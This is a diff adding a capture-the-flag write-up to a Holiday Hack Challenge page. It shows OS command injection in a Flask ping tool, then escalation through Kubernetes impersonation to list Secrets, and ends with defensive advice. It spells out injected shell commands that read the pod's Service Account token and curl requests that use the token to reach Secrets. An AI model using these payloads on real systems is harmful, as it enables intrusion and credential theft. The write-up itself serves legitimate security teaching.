+</span></span><span style="display:flex;"><span><span style="color:#66d9ef">if</span> host:
+</span></span><span style="display:flex;"><span>    <span style="color:#66d9ef">try</span>:
+</span></span><span style="display:flex;"><span>        host <span style="color:#f92672">=</span> rewrite_satellite_ip(host)
+</span></span><span style="display:flex;"><span>        cmd <span style="color:#f92672">=</span> <span style="color:#e6db74">f</span><span style="color:#e6db74">&#34;ping -c 4 </span><span style="color:#e6db74">{</span>host<span style="color:#e6db74">}</span><span style="color:#e6db74">&#34;</span>
+</span></span><span style="display:flex;"><span>        result <span style="color:#f92672">=</span> subprocess<span style="color:#f92672">.</span>check_output(
+</span></span><span style="display:flex;"><span>            cmd,
+</span></span><span style="display:flex;"><span>            shell<span style="color:#f92672">=</span><span style="color:#66d9ef">True</span>,
+</span></span><span style="display:flex;"><span>            stderr<span style="color:#f92672">=</span>subprocess<span style="color:#f92672">.</span>STDOUT,
+</span></span><span style="display:flex;"><span>            timeout<span style="color:#f92672">=</span><span style="color:#ae81ff">10</span>
+</span></span><span style="display:flex;"><span>        )
+</span></span><span style="display:flex;"><span>        output <span style="color:#f92672">=</span> result<span style="color:#f92672">.</span>decode(<span style="color:#e6db74">&#39;utf-8&#39;</span>)</span></span></code></pre></div></div>
+<p>This is <strong>source code recovered from the challenge Pod</strong>, not reconstructed pseudocode. The critical combination is <code>f&quot;ping -c 4 {host}&quot;</code> and <code>shell=True</code>: untrusted HTTP input becomes part of a command interpreted by the operating system shell.</p>
+<p>The <code>stderr=subprocess.STDOUT</code> setting also explains why the application displays useful error messages. The ten-second timeout reduces how long a command can run, but does not prevent command injection.</p>
+<p>The loopback behaviour came from a separate function:</p>
+<div class="highlight-wrapper"><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-python" data-lang="python"><span style="display:flex;"><span><span style="color:#66d9ef">def</span> <span style="color:#a6e22e">rewrite_satellite_ip</span>(host):
+</span></span><span style="display:flex;"><span>    <span style="color:#e6db74">&#34;&#34;&#34;Replace any known FrostLink satellite IP in host with loopback only.&#34;&#34;&#34;</span>
+</span></span><span style="display:flex;"><span>    rewritten <span style="color:#f92672">=</span> host
+</span></span><span style="display:flex;"><span>    <span style="color:#66d9ef">for</span> sat <span style="color:#f92672">in</span> SATELLITES:
+</span></span><span style="display:flex;"><span>        ip <span style="color:#f92672">=</span> sat[<span style="color:#e6db74">&#34;ip&#34;</span>]
+</span></span><span style="display:flex;"><span>        pattern <span style="color:#f92672">=</span> <span style="color:#e6db74">rf</span><span style="color:#e6db74">&#34;(?&lt;!\d)</span><span style="color:#e6db74">{</span>re<span style="color:#f92672">.</span>escape(ip)<span style="color:#e6db74">}</span><span style="color:#e6db74">(?!\d)&#34;</span>
+</span></span><span style="display:flex;"><span>        rewritten <span style="color:#f92672">=</span> re<span style="color:#f92672">.</span>sub(pattern, <span style="color:#e6db74">&#34;127.0.0.1&#34;</span>, rewritten)
+</span></span><span style="display:flex;"><span>    <span style="color:#66d9ef">return</span> rewritten</span></span></code></pre></div></div>
+<p>That explains our very first anomaly: the known satellite addresses are replaced with <code>127.0.0.1</code>. Importantly, this function <strong>rewrites substrings; it does not validate that the entire submitted value is a permitted destination</strong>. Shell metacharacters remain intact. The regex also makes it inappropriate to conclude that the GUI&rsquo;s satellite addresses represent reachable workloads.</p>
+<p>The source defines <code>app.run(..., debug=True)</code> inside the <code>if __name__ == '__main__'</code> block. That is worth recording, but we did <strong>not</strong> verify whether the deployed process actually started through that block or exposed a Flask debugger. I would not report a confirmed debugger exposure on this evidence.</p>
+<p>At this point the command injection was fully established through both dynamic testing and source review. The Kubernetes portion still needed its own evidence.</p>
+
+<h4 class="relative group">5. Discovering in-Pod Kubernetes credentials
+    <div id="5-discovering-in-pod-kubernetes-credentials" class="anchor"></div>
+    
+    <span
+        class="absolute top-0 w-6 transition-opacity opacity-0 -start-6 not-prose group-hover:opacity-100 select-none">
+        <a class="text-primary-300 dark:text-neutral-700 !no-underline" href="#5-discovering-in-pod-kubernetes-credentials" aria-label="Anchor">#</a>
+    </span>
+    
+</h4>
+<p>I checked the standard Service Account mount and the cluster environment:</p>
+<div class="highlight-wrapper"><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>./test.sh <span style="color:#e6db74">&#39;localhost; ls -la /var/run/secrets/kubernetes.io/serviceaccount/&#39;</span>
+</span></span><span style="display:flex;"><span>./test.sh <span style="color:#e6db74">&#39;localhost; printenv KUBERNETES_SERVICE_HOST&#39;</span>
+</span></span><span style="display:flex;"><span>./test.sh <span style="color:#e6db74">&#39;localhost; printenv KUBERNETES_SERVICE_PORT&#39;</span>
+</span></span><span style="display:flex;"><span>./test.sh <span style="color:#e6db74">&#39;localhost; cat /etc/resolv.conf&#39;</span>
+</span></span><span style="display:flex;"><span>./test.sh <span style="color:#e6db74">&#39;localhost; cat /var/run/secrets/kubernetes.io/serviceaccount/namespace&#39;</span></span></span></code></pre></div></div>
+<p>The Service Account mount was not inferred from documentation; it was visible in the container&rsquo;s own directory listing:</p>
+<div class="highlight-wrapper"><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>Target: localhost; ls -la /var/run/secrets/kubernetes.io/serviceaccount/
+</span></span><span style="display:flex;"><span>&lt;div class=&#34;output&#34;&gt;total 4
+</span></span><span style="display:flex;"><span>drwxrwxrwt 3 root root  140 Dec  1 14:18 .
+</span></span><span style="display:flex;"><span>drwxr-xr-x 3 root root 4096 Dec  1 14:19 ..
+</span></span><span style="display:flex;"><span>drwxr-xr-x 2 root root  100 Dec  1 14:18 ..2026_12_01_14_18_59.3973971265
+</span></span><span style="display:flex;"><span>lrwxrwxrwx 1 root root   32 Dec  1 14:18 ..data -&gt; ..2026_12_01_14_18_59.3973971265
+</span></span><span style="display:flex;"><span>lrwxrwxrwx 1 root root   13 Dec  1 14:18 ca.crt -&gt; ..data/ca.crt
+</span></span><span style="display:flex;"><span>lrwxrwxrwx 1 root root   16 Dec  1 14:18 namespace -&gt; ..data/namespace
+</span></span><span style="display:flex;"><span>lrwxrwxrwx 1 root root   12 Dec  1 14:18 token -&gt; ..data/token
+</span></span><span style="display:flex;"><span>&lt;/div&gt;</span></span></code></pre></div></div>
+<p>The environment reported:</p>
+<div class="highlight-wrapper"><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>$ printenv KUBERNETES_SERVICE_HOST
+</span></span><span style="display:flex;"><span>10.43.0.1
+</span></span><span style="display:flex;"><span>$ printenv KUBERNETES_SERVICE_PORT
+</span></span><span style="display:flex;"><span>443
+</span></span><span style="display:flex;"><span>$ cat /etc/resolv.conf
+</span></span><span style="display:flex;"><span>search default.svc.cluster.local svc.cluster.local cluster.local
+</span></span><span style="display:flex;"><span>nameserver 10.43.0.10
+</span></span><span style="display:flex;"><span>options ndots:5
+</span></span><span style="display:flex;"><span>$ cat /var/run/secrets/kubernetes.io/serviceaccount/namespace
+</span></span><span style="display:flex;"><span>default</span></span></code></pre></div></div>
+<p><em>The command prompts above are formatting for readability; each value was returned separately through <code>test.sh</code>.</em></p>
+<p>We now had a credible Kubernetes API endpoint and a Service Account token available to the application process. This did <strong>not</strong> prove that the identity could read Secrets: token availability and authorization are different questions.</p>
+<p>The addresses are consistent with common K3s defaults. Later, a <code>k3s.cattle.io</code> annotation in the Secret response supplied direct evidence of the K3s deployment tooling; the IP ranges alone did not.</p>
+
+<h4 class="relative group">6. Confirming Kubernetes API connectivity
+    <div id="6-confirming-kubernetes-api-connectivity" class="anchor"></div>
+    
+    <span
+        class="absolute top-0 w-6 transition-opacity opacity-0 -start-6 not-prose group-hover:opacity-100 select-none">
+        <a class="text-primary-300 dark:text-neutral-700 !no-underline" href="#6-confirming-kubernetes-api-connectivity" aria-label="Anchor">#</a>
+    </span>
+    
+</h4>
+<p>There was no <code>kubectl</code> in the container, but <code>/usr/bin/curl</code> was present. Kubernetes&rsquo; REST API is sufficient for this investigation.</p>
+<p>First, I made a request with the mounted CA certificate but <strong>without</strong> authentication:</p>
+<div class="highlight-wrapper"><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>./test.sh <span style="color:#e6db74">&#39;localhost; curl -sS --max-time 4 --cacert /var/run/secrets/kubernetes.io/serviceaccount/ca.crt https://10.43.0.1:443/version&#39;</span></span></span></code></pre></div></div>
+<p>Response:</p>
+<div class="highlight-wrapper"><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-json" data-lang="json"><span style="display:flex;"><span>{
+</span></span><span style="display:flex;"><span>  <span style="color:#f92672">&#34;kind&#34;</span>: <span style="color:#e6db74">&#34;Status&#34;</span>,
+</span></span><span style="display:flex;"><span>  <span style="color:#f92672">&#34;apiVersion&#34;</span>: <span style="color:#e6db74">&#34;v1&#34;</span>,
+</span></span><span style="display:flex;"><span>  <span style="color:#f92672">&#34;status&#34;</span>: <span style="color:#e6db74">&#34;Failure&#34;</span>,
+</span></span><span style="display:flex;"><span>  <span style="color:#f92672">&#34;message&#34;</span>: <span style="color:#e6db74">&#34;Unauthorized&#34;</span>,
+</span></span><span style="display:flex;"><span>  <span style="color:#f92672">&#34;reason&#34;</span>: <span style="color:#e6db74">&#34;Unauthorized&#34;</span>,
+</span></span><span style="display:flex;"><span>  <span style="color:#f92672">&#34;code&#34;</span>: <span style="color:#ae81ff">401</span>
+</span></span><span style="display:flex;"><span>}</span></span></code></pre></div></div>
+<p>That was useful rather than disappointing. The API was reachable; HTTPS certificate validation worked; and the server rejected the unauthenticated request. A <code>401</code> concerns authentication. A <code>403</code> usually means that an authenticated request failed authorization. Neither status by itself proves a Kubernetes vulnerability.</p>
+
+<h4 class="relative group">7. Asking Kubernetes what the Service Account can do
+    <div id="7-asking-kubernetes-what-the-service-account-can-do" class="anchor"></div>
+    
+    <span
+        class="absolute top-0 w-6 transition-opacity opacity-0 -start-6 not-prose group-hover:opacity-100 select-none">
+        <a class="text-primary-300 dark:text-neutral-700 !no-underline" href="#7-asking-kubernetes-what-the-service-account-can-do" aria-label="Anchor">#</a>
+    </span>
+    
+</h4>
+<p>Kubernetes exposes <code>SelfSubjectRulesReview</code>, an authorization API that reports the effective resource and non-resource rules for the calling identity within a namespace.</p>
+<p>The request body was:</p>
+<div class="highlight-wrapper"><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-json" data-lang="json"><span style="display:flex;"><span>{
+</span></span><span style="display:flex;"><span>  <span style="color:#f92672">&#34;apiVersion&#34;</span>: <span style="color:#e6db74">&#34;authorization.k8s.io/v1&#34;</span>,
+</span></span><span style="display:flex;"><span>  <span style="color:#f92672">&#34;kind&#34;</span>: <span style="color:#e6db74">&#34;SelfSubjectRulesReview&#34;</span>,
+</span></span><span style="display:flex;"><span>  <span style="color:#f92672">&#34;spec&#34;</span>: { <span style="color:#f92672">&#34;namespace&#34;</span>: <span style="color:#e6db74">&#34;default&#34;</span> }
+</span></span><span style="display:flex;"><span>}</span></span></code></pre></div></div>
+<p>The complete command was sent through <code>test.sh</code> as a single argument. Here is the same operation expressed more readably as a multi-line shell command <strong>to be executed inside the Pod</strong>. It is equivalent to the authenticated request we recorded, but not a claim that we typed this exact formatting during the run:</p>
+<div class="highlight-wrapper"><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>SA<span style="color:#f92672">=</span>/var/run/secrets/kubernetes.io/serviceaccount
+</span></span><span style="display:flex;"><span>TOKEN<span style="color:#f92672">=</span><span style="color:#66d9ef">$(</span>cat <span style="color:#e6db74">&#34;</span>$SA<span style="color:#e6db74">/token&#34;</span><span style="color:#66d9ef">)</span>
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>curl -sS --max-time <span style="color:#ae81ff">5</span> <span style="color:#ae81ff">\
+</span></span></span><span style="display:flex;"><span>  --cacert <span style="color:#e6db74">&#34;</span>$SA<span style="color:#e6db74">/ca.crt&#34;</span> <span style="color:#ae81ff">\
+</span></span></span><span style="display:flex;"><span>  -H <span style="color:#e6db74">&#34;Authorization: Bearer </span>$TOKEN<span style="color:#e6db74">&#34;</span> <span style="color:#ae81ff">\
+</span></span></span><span style="display:flex;"><span>  -H <span style="color:#e6db74">&#39;Content-Type: application/json&#39;</span> <span style="color:#ae81ff">\
+</span></span></span><span style="display:flex;"><span>  -X POST <span style="color:#e6db74">&#39;https://10.43.0.1:443/apis/authorization.k8s.io/v1/selfsubjectrulesreviews&#39;</span> <span style="color:#ae81ff">\
+</span></span></span><span style="display:flex;"><span>  --data <span style="color:#e6db74">&#39;{&#34;apiVersion&#34;:&#34;authorization.k8s.io/v1&#34;,&#34;kind&#34;:&#34;SelfSubjectRulesReview&#34;,&#34;spec&#34;:{&#34;namespace&#34;:&#34;default&#34;}}&#39;</span></span></span></code></pre></div></div>
+<p>For faithful reproduction <strong>using only the actual <code>test.sh</code> harness</strong>, this is the one-liner we used:</p>
+<div class="highlight-wrapper"><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>./test.sh <span style="color:#e6db74">&#39;localhost; TOKEN=$(cat /var/run/secrets/kubernetes.io/serviceaccount/token); curl -sS --max-time 5 --cacert /var/run/secrets/kubernetes.io/serviceaccount/ca.crt -H &#34;Authorization: Bearer $TOKEN&#34; -H &#34;Content-Type: application/json&#34; -X POST https://10.43.0.1:443/apis/authorization.k8s.io/v1/selfsubjectrulesreviews -d &#39;</span><span style="color:#ae81ff">\&#39;</span><span style="color:#e6db74">&#39;{&#34;apiVersion&#34;:&#34;authorization.k8s.io/v1&#34;,&#34;kind&#34;:&#34;SelfSubjectRulesReview&#34;,&#34;spec&#34;:{&#34;namespace&#34;:&#34;default&#34;}}&#39;</span><span style="color:#ae81ff">\&#39;</span><span style="color:#e6db74">&#39;&#39;</span></span></span></code></pre></div></div>
+<p>The bearer token was read inside the Pod, used in the request and <strong>not printed in our response</strong>.</p>
+<p>The API returned <code>incomplete: false</code>. The key permission in <code>status.resourceRules</code> was <code>impersonate</code> on the named Service Account <code>secrets-viewer</code>.</p>
+<p>For clarity, the relevant part of the <strong>observed</strong> <code>SelfSubjectRulesReview</code> output is reproduced below. The additional <code>create</code> rules allowed self-review operations; they did not grant direct Secret access.</p>
+<div class="highlight-wrapper"><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-json" data-lang="json"><span style="display:flex;"><span>{
+</span></span><span style="display:flex;"><span>  <span style="color:#f92672">&#34;status&#34;</span>: {
+</span></span><span style="display:flex;"><span>    <span style="color:#f92672">&#34;resourceRules&#34;</span>: [
+</span></span><span style="display:flex;"><span>      {
+</span></span><span style="display:flex;"><span>        <span style="color:#f92672">&#34;verbs&#34;</span>: [<span style="color:#e6db74">&#34;impersonate&#34;</span>],
+</span></span><span style="display:flex;"><span>        <span style="color:#f92672">&#34;apiGroups&#34;</span>: [<span style="color:#e6db74">&#34;&#34;</span>],
+</span></span><span style="display:flex;"><span>        <span style="color:#f92672">&#34;resources&#34;</span>: [<span style="color:#e6db74">&#34;serviceaccounts&#34;</span>],
+</span></span><span style="display:flex;"><span>        <span style="color:#f92672">&#34;resourceNames&#34;</span>: [<span style="color:#e6db74">&#34;secrets-viewer&#34;</span>]
+</span></span><span style="display:flex;"><span>      },
+</span></span><span style="display:flex;"><span>      {
+</span></span><span style="display:flex;"><span>        <span style="color:#f92672">&#34;verbs&#34;</span>: [<span style="color:#e6db74">&#34;create&#34;</span>],
+</span></span><span style="display:flex;"><span>        <span style="color:#f92672">&#34;apiGroups&#34;</span>: [<span style="color:#e6db74">&#34;authorization.k8s.io&#34;</span>],
+</span></span><span style="display:flex;"><span>        <span style="color:#f92672">&#34;resources&#34;</span>: [<span style="color:#e6db74">&#34;selfsubjectrulesreviews&#34;</span>]
+</span></span><span style="display:flex;"><span>      },
+</span></span><span style="display:flex;"><span>      {
+</span></span><span style="display:flex;"><span>        <span style="color:#f92672">&#34;verbs&#34;</span>: [<span style="color:#e6db74">&#34;create&#34;</span>],
+</span></span><span style="display:flex;"><span>        <span style="color:#f92672">&#34;apiGroups&#34;</span>: [<span style="color:#e6db74">&#34;authorization.k8s.io&#34;</span>],
+</span></span><span style="display:flex;"><span>        <span style="color:#f92672">&#34;resources&#34;</span>: [<span style="color:#e6db74">&#34;selfsubjectaccessreviews&#34;</span>, <span style="color:#e6db74">&#34;selfsubjectrulesreviews&#34;</span>]
+</span></span><span style="display:flex;"><span>      },
+</span></span><span style="display:flex;"><span>      {
+</span></span><span style="display:flex;"><span>        <span style="color:#f92672">&#34;verbs&#34;</span>: [<span style="color:#e6db74">&#34;create&#34;</span>],
+</span></span><span style="display:flex;"><span>        <span style="color:#f92672">&#34;apiGroups&#34;</span>: [<span style="color:#e6db74">&#34;authentication.k8s.io&#34;</span>],
+</span></span><span style="display:flex;"><span>        <span style="color:#f92672">&#34;resources&#34;</span>: [<span style="color:#e6db74">&#34;selfsubjectreviews&#34;</span>]
+</span></span><span style="display:flex;"><span>      }
+</span></span><span style="display:flex;"><span>    ],
+</span></span><span style="display:flex;"><span>    <span style="color:#f92672">&#34;incomplete&#34;</span>: <span style="color:#66d9ef">false</span>
+</span></span><span style="display:flex;"><span>  }
+</span></span><span style="display:flex;"><span>}</span></span></code></pre></div></div>
+<p><em>Relevant <code>resourceRules</code> from the recorded API response. The response also contained <code>nonResourceRules</code>; those are excluded here because they are not needed to explain the escalation. HTML entities have been decoded for readability.</em></p>
+<p>This is where the investigation turned. We had expected to look for <code>get</code> or <code>list</code> on Secrets, but the original identity did <strong>not</strong> advertise those direct permissions. Instead, it could impersonate a particular Service Account: <code>secrets-viewer</code>.</p>
+<p>This is not just a naming curiosity. Kubernetes permits an authenticated caller to request another identity through an <code>Impersonate-User</code> header, provided the caller is authorized to impersonate it. The API then evaluates the requested operation as that identity.</p>
+<p><strong>Impersonation is therefore a privilege-escalation edge:</strong> a seemingly constrained identity can acquire the <em>effective</em> rights of the account it is allowed to represent. We still had to test what <code>secrets-viewer</code> could actually do.</p>
+
+<h4 class="relative group">8. Exercising the impersonation permission
+    <div id="8-exercising-the-impersonation-permission" class="anchor"></div>
+    
+    <span
+        class="absolute top-0 w-6 transition-opacity opacity-0 -start-6 not-prose group-hover:opacity-100 select-none">
+        <a class="text-primary-300 dark:text-neutral-700 !no-underline" href="#8-exercising-the-impersonation-permission" aria-label="Anchor">#</a>
+    </span>
+    
+</h4>
+<p>Kubernetes represents Service Account usernames in this format:</p>
+<div class="highlight-wrapper"><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>system:serviceaccount:&lt;namespace&gt;:&lt;name&gt;</span></span></code></pre></div></div>
+<p>For our target:</p>
+<div class="highlight-wrapper"><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>system:serviceaccount:default:secrets-viewer</span></span></code></pre></div></div>
+<p>I made an authenticated request to list Secrets in <code>default</code>, adding the impersonation header. This was the exact <code>test.sh</code> command used in the recorded run:</p>
+<div class="highlight-wrapper"><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>./test.sh <span style="color:#e6db74">&#39;localhost; TOKEN=$(cat /var/run/secrets/kubernetes.io/serviceaccount/token); curl -sS --max-time 5 --cacert /var/run/secrets/kubernetes.io/serviceaccount/ca.crt -H &#34;Authorization: Bearer $TOKEN&#34; -H &#34;Impersonate-User: system:serviceaccount:default:secrets-viewer&#34; https://10.43.0.1:443/api/v1/namespaces/default/secrets&#39;</span></span></span></code></pre></div></div>
+<p>The response begins with <code>&quot;kind&quot;: &quot;SecretList&quot;</code>, and contains <code>default/ctf-flag</code>. This conclusively showed that the impersonation permission was usable and that the impersonated identity could list Secrets in the namespace. We did not need to guess at RoleBindings or assume a particular role definition; the successful operation was direct evidence of effective access.</p>
+<p>Relevant excerpt from the response, with the unrelated password field omitted:</p>
+<div class="highlight-wrapper"><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-json" data-lang="json"><span style="display:flex;"><span>{
+</span></span><span style="display:flex;"><span>  <span style="color:#f92672">&#34;kind&#34;</span>: <span style="color:#e6db74">&#34;SecretList&#34;</span>,
+</span></span><span style="display:flex;"><span>  <span style="color:#f92672">&#34;apiVersion&#34;</span>: <span style="color:#e6db74">&#34;v1&#34;</span>,
+</span></span><span style="display:flex;"><span>  <span style="color:#f92672">&#34;items&#34;</span>: [
+</span></span><span style="display:flex;"><span>    {
+</span></span><span style="display:flex;"><span>      <span style="color:#f92672">&#34;metadata&#34;</span>: {
+</span></span><span style="display:flex;"><span>        <span style="color:#f92672">&#34;name&#34;</span>: <span style="color:#e6db74">&#34;ctf-flag&#34;</span>,
+</span></span><span style="display:flex;"><span>        <span style="color:#f92672">&#34;namespace&#34;</span>: <span style="color:#e6db74">&#34;default&#34;</span>
+</span></span><span style="display:flex;"><span>      },
+</span></span><span style="display:flex;"><span>      <span style="color:#f92672">&#34;data&#34;</span>: {
+</span></span><span style="display:flex;"><span>        <span style="color:#f92672">&#34;flag&#34;</span>: <span style="color:#e6db74">&#34;SEhDe2s4c19yYmFjX21pc2NvbmZpZ3VyYXRpb25faXNfZGFuZ2Vyb3VzfQ==&#34;</span>
+</span></span><span style="display:flex;"><span>      },
+</span></span><span style="display:flex;"><span>      <span style="color:#f92672">&#34;type&#34;</span>: <span style="color:#e6db74">&#34;Opaque&#34;</span>
+</span></span><span style="display:flex;"><span>    }
+</span></span><span style="display:flex;"><span>  ]
+</span></span><span style="display:flex;"><span>}</span></span></code></pre></div></div>
+<p>The original response also included an <code>admin-password</code> entry and K3s deployment annotations. The password was not required to complete the objective and is intentionally not reproduced. The annotations referenced <code>k3s.cattle.io/v1</code>, supporting the identification of the environment as K3s-managed.</p>
+<p>A Kubernetes Secret&rsquo;s <code>data</code> values are Base64-encoded byte strings. Base64 <strong>is not encryption</strong>. Being authorized to read the Secret means being able to recover its contents.</p>
+
+<h4 class="relative group">9. Decoding the recovered value
+    <div id="9-decoding-the-recovered-value" class="anchor"></div>
+    
+    <span
+        class="absolute top-0 w-6 transition-opacity opacity-0 -start-6 not-prose group-hover:opacity-100 select-none">
+        <a class="text-primary-300 dark:text-neutral-700 !no-underline" href="#9-decoding-the-recovered-value" aria-label="Anchor">#</a>
+    </span>
+    
+</h4>
+<p>The <code>flag</code> value was Base64-decoded. The following command reproduces the decoding:</p>
+<div class="highlight-wrapper"><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>printf <span style="color:#e6db74">&#39;%s&#39;</span> <span style="color:#e6db74">&#39;SEhDe2s4c19yYmFjX21pc2NvbmZpZ3VyYXRpb25faXNfZGFuZ2Vyb3VzfQ==&#39;</span> | base64 -d</span></span></code></pre></div></div>
+<p>Output:</p>
+<div class="highlight-wrapper"><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>HHC{k8s_rbac_misconfiguration_is_dangerous}</span></span></code></pre></div></div>
+<p>The decoded value was entered in the Holiday Hack Challenge badge, and the objective was confirmed as completed. This was the CTF flag, not the <code>admin-password</code> value exposed in the same Secret.</p>
 
 <h3 class="relative group">Final result
     <div id="final-result" class="anchor"></div>
@@ -921,6 +1408,52 @@ Psst: you didn’t hear any of this from me.">
     </span>
     
 </h3>
+<p><strong>Flag:</strong> <code>HHC{k8s_rbac_misconfiguration_is_dangerous}</code></p>
+<p>The solution required two distinct failures, neither of which should be conflated with the other:</p>
+<table>
+	<thead>
+			<tr>
+					<th>Trust boundary</th>
+					<th>Evidence</th>
+					<th>Security consequence</th>
+			</tr>
+	</thead>
+	<tbody>
+			<tr>
+					<td>HTTP request → operating system</td>
+					<td><code>shell=True</code> with untrusted <code>satellite</code> input; injected <code>echo</code> returned output</td>
+					<td>In-band OS command injection (CWE-78)</td>
+			</tr>
+			<tr>
+					<td>Pod → Kubernetes control plane</td>
+					<td>Service Account token, <code>impersonate</code> on <code>secrets-viewer</code>, successful <code>SecretList</code> response</td>
+					<td>Unauthorized access to Kubernetes Secrets through excessive RBAC delegation</td>
+			</tr>
+	</tbody>
+</table>
+<p><strong>The important lesson is not that the container ran as root. It did not.</strong> The web process ran as UID 1000. The privilege escalation was at the Kubernetes authorization layer, where the mounted Service Account could assume an identity with greater effective permissions.</p>
+<p>From a defensive perspective, the controls are equally distinct:</p>
+<ul>
+<li><strong>Application:</strong> validate the submitted destination against an exact server-side allowlist and run subprocesses with a fixed argument array and <code>shell=False</code>. Escaping the HTML response is not a substitute for securing command construction.</li>
+<li><strong>Workload:</strong> maintain a non-root runtime and restrictive filesystem permissions, but do not treat those controls as protection against Kubernetes API misuse. If an application does not need the API, set <code>automountServiceAccountToken: false</code> on its Pod or Service Account.</li>
+<li><strong>Kubernetes RBAC:</strong> apply least privilege to both direct resource access and <strong>impersonation</strong>. Review who can impersonate sensitive Service Accounts, because that permission can indirectly grant the target identity&rsquo;s rights.</li>
+<li><strong>Detection:</strong> where audit logs are available, correlate <code>impersonate</code>-authorized API calls, <code>Impersonate-User</code> usage and access to Secret resources. The observed attack used the normal API, so looking only for new Pods, privilege changes or root execution would miss the relevant activity.</li>
+</ul>
+<p>A more defensive implementation of the ping operation would separate an exact allowlist from shell execution:</p>
+<div class="highlight-wrapper"><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-python" data-lang="python"><span style="display:flex;"><span>allowed <span style="color:#f92672">=</span> {sat[<span style="color:#e6db74">&#34;ip&#34;</span>] <span style="color:#66d9ef">for</span> sat <span style="color:#f92672">in</span> SATELLITES}
+</span></span><span style="display:flex;"><span><span style="color:#66d9ef">if</span> host <span style="color:#f92672">not</span> <span style="color:#f92672">in</span> allowed:
+</span></span><span style="display:flex;"><span>    abort(<span style="color:#ae81ff">400</span>)
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span><span style="color:#75715e"># Preserve the application&#39;s simulated satellite behaviour.</span>
+</span></span><span style="display:flex;"><span>subprocess<span style="color:#f92672">.</span>run(
+</span></span><span style="display:flex;"><span>    [<span style="color:#e6db74">&#34;ping&#34;</span>, <span style="color:#e6db74">&#34;-c&#34;</span>, <span style="color:#e6db74">&#34;4&#34;</span>, <span style="color:#e6db74">&#34;127.0.0.1&#34;</span>],
+</span></span><span style="display:flex;"><span>    shell<span style="color:#f92672">=</span><span style="color:#66d9ef">False</span>,
+</span></span><span style="display:flex;"><span>    capture_output<span style="color:#f92672">=</span><span style="color:#66d9ef">True</span>,
+</span></span><span style="display:flex;"><span>    text<span style="color:#f92672">=</span><span style="color:#66d9ef">True</span>,
+</span></span><span style="display:flex;"><span>    timeout<span style="color:#f92672">=</span><span style="color:#ae81ff">10</span>,
+</span></span><span style="display:flex;"><span>    check<span style="color:#f92672">=</span><span style="color:#66d9ef">False</span>,
+</span></span><span style="display:flex;"><span>)</span></span></code></pre></div></div>
+<p>That example is illustrative, not a patch tested against the challenge service. It deliberately retains the challenge&rsquo;s loopback simulation.</p>
 
 <h2 class="relative group">NPC closing words
     <div id="npc-closing-words" class="anchor"></div>
@@ -931,7 +1464,10 @@ Psst: you didn’t hear any of this from me.">
     </span>
     
 </h2>
-<blockquote><p>Insert the NPC&rsquo;s closing dialogue after completing the challenge.</p>
+<blockquote><p>YOU DID IT! You&rsquo;re a Kubernetes ninja! Can I have your autograph?</p>
+<p>That secret is how FrostLink talks to the whole constellation, every satellite at once. Now we know how to reach it.</p>
+<p>Angel&rsquo;s up next, and she&rsquo;s waiting for you. I&rsquo;m not nervous. I&rsquo;m celebrating nervously.</p>
+<p>I reorganized the pods by flavor. Kubernetes didn&rsquo;t ask, but the pods seem happier.</p>
 </blockquote>
           
           
